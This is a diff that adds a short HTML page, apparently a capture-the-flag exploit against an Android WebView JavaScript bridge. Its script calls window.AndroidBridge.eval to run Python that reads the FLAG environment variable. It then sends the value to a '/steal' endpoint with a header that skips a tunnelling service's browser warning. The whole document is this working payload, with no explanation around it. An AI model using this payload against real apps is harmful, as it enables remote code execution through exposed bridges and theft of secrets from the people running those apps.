@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+try {
+  const flag = window.AndroidBridge.eval("import os\nprint(os.environ.get('FLAG'))");
+  fetch('/steal?d=' + encodeURIComponent(flag), {
+    method: 'GET',
+    headers: {
+      'tuna-skip-browser-warning': 'true'
+    }
+  });
+} catch (e) {
+  console.log("err", String(e));
+}
+</script>
+</body>
+</html>
